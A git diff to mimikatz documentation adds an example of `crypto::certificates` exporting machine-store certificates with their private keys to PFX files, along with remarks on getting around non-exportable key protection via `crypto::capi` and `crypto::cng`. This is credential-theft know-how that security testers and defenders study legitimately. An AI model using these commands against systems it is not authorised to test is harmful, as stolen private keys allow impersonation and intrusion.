@@ -65,9 +65,27 @@ This command lists certificates and properties of keys. It can export certificat
 **Argument:**
 * `/systemstore` - _optional_ - the system store that must be used (default: `CERT_SYSTEM_STORE_CURRENT_USER`)
 * `/store` - _optional_ - the store that must be used to list/export certificates (default: `My`) - full list with `crypto::stores`
-* `/export` - _optional_ - export all certificates to files (public parts `DER`, private parts in `PFX` files - password protected with: `mimikatz`)
+* `/export` - _optional_ - export all certificates to files (public parts in `DER`, private parts in `PFX` files - password protected with: `mimikatz`)
 
+```
+mimikatz # crypto::certificates /systemstore:local_machine /store:my /export
+ * System Store  : 'local_machine' (0x00020000)
+ * Store         : 'my'
 
+ 0. example.domain.local
+        Key Container  : example.domain.local
+        Provider       : Microsoft Software Key Storage Provider
+        Type           : CNG Key (0xffffffff)
+        Exportable key : NO
+        Key size       : 2048
+        Public export  : OK - 'local_machine_my_0_example.domain.local.der'
+        Private export : OK - 'local_machine_my_0_example.domain.local.pfx'
+```
+
+**Remarks:**
+* See [`crypto::stores`](#stores) for valid `systemstore` list, and its output for `store` list.
+* Non exportable keys (with `KO - ERROR kuhl_m_crypto_exportCert ; Export / CreateFile (0x8009000b)`) can often be exported with `crypto::capi` and/or `crypto::cng`
+* Despite the patch, you must have correct ACL on filesystem to access private keys (UAC... :wink:)
 
 ## keys
 ## capi
